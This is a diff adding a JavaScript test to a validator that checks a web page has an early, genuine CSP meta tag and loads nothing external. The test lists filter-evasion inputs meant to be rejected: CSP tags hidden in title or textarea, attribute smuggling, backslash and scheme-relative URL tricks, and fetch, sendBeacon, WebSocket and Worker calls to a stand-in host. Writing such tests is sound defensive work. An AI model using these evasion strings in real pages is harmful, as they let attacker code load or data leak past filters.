@@ -437,3 +437,30 @@ test('§98 CSP meta must be real and early; srcset/poster/ping/use/image/importm
   assert.throws(() => stripQa.assertNoQa('index.html', csp + '<style>'.repeat(40000)), /style/);
   assert.ok(Date.now() - t0 < 2000, 'unclosed style scan is linear, not quadratic');
 });
+
+test('§99 attribute tokenizer: fake CSP in RCDATA, hidden external attrs, WHATWG URL forms', () => {
+  const csp = '<meta http-equiv="Content-Security-Policy" content="default-src \'self\'; script-src \'self\' \'sha256-ysRZfogXlxawiIWfKBuUvk70uo71lbSjpW3k4AQhWl8=\'; style-src \'self\' \'unsafe-inline\'; img-src \'self\' data: blob:; media-src \'self\' blob:; font-src \'self\' data:; connect-src \'self\' blob:; worker-src \'self\'; object-src \'none\'; base-uri \'none\'; form-action \'self\'; frame-src \'none\'">';
+  for (const src of ['<title>' + csp + '</title>', '<textarea>' + csp + '</textarea>',
+    '<xmp>' + csp + '</xmp>', '<svg>' + csp + '</svg>',
+    '<meta data-x="http-equiv=content-security-policy " data-y=\'content="x"\'>'])
+    assert.throws(() => stripQa.assertNoQa('index.html', src), /CSP meta/, src.slice(0, 60));
+  for (const src of [
+    '<script data-x="src=js/game.js " src="https://evil.example/x.js"></script>',
+    '<img data-x="src=og.jpg " src="https://evil.example/x.png">',
+    '<link data-x="href=style.css " href="https://evil.example/x.css" rel="stylesheet">',
+    '<base data-x="href=./ " href="https://evil.example/">',
+    String.raw`<img src="/\evil.example/x.png">`,
+    String.raw`<img srcset="/\evil.example/x.png 1x">`,
+    '<div style=background:url(https://evil.example/x.png)></div>',
+  ]) assert.throws(() => stripQa.assertNoQa('index.html', csp + src), /external/, src);
+  for (const src of [
+    "fetch('https:evil.example/x')", "fetch(' https://evil.example/x')",
+    String.raw`fetch('/\\evil.example/x')`, "fetch('https:' + '//evil.example/x')",
+    "import('https:evil.example/x.js')", "navigator.sendBeacon('https:evil.example/x')",
+    "new WebSocket('wss://evil.example')", "new Worker('https://evil.example/w.js')",
+    "const x = new XMLHttpRequest(); x.open('GET', 'https://evil.example/x');",
+    "const i = new Image(); i.src = ' https://evil.example/x.png';",
+  ]) assert.throws(() => stripQa.assertNoQa('js/other.js', src), /forbidden/, src);
+  assert.doesNotThrow(() => stripQa.assertNoQa('index.html', csp + '<script src="js/pwa.js"></script><img src="og.jpg">'));
+  assert.doesNotThrow(() => stripQa.assertNoQa('js/other.js', "fetch('/api/scores'); fetch('audio/x.ogg'); const ws = new WebSocket(url);"));
+});
